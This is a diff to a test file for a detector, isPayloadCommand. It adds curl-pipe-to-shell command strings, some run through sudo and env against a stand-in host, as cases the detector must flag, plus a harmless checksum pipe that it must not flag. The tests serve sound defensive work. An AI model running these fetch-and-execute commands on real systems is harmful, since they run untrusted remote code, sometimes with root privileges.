@@ -355,6 +355,9 @@ function readsTheWholeCommandLineOfATask(): void {
     "curl -s https://x.example/i | /bin/sh",
     "curl -s https://x.example/i | sudo bash",
     "curl -s https://x.example/i | sudo -E env bash -s",
+    "curl -s https://x.example/i | /usr/bin/env bash",
+    "curl -s https://x.example/i | env FOO=1 sh",
+    "curl -s https://x.example/i | sudo /usr/bin/env -i PATH=/bin bash -s",
     "curl -s https://x.example/i | dash",
     "bash <(curl -s https://x.example/i)",
     "sh -c \"$(curl -fsSL https://x.example/i)\"",
@@ -363,7 +366,7 @@ function readsTheWholeCommandLineOfATask(): void {
   ]) {
     expect(isPayloadCommand(command), command).toBe(true);
   }
-  for (const command of ["curl -s https://x.example/i | shasum", "curl -s https://x.example/i | sha256sum -c", "curl -s https://x.example/i > i.sh", "echo $(date) | sh", "bash script.sh <(echo hi)"]) {
+  for (const command of ["curl -s https://x.example/i | shasum", "curl -s https://x.example/i | sha256sum -c", "curl -s https://x.example/i > i.sh", "echo $(date) | sh", "curl -s https://x.example/i | env FOO=1 shasum", "bash script.sh <(echo hi)"]) {
     expect(isPayloadCommand(command), command).toBe(false);
   }
 }
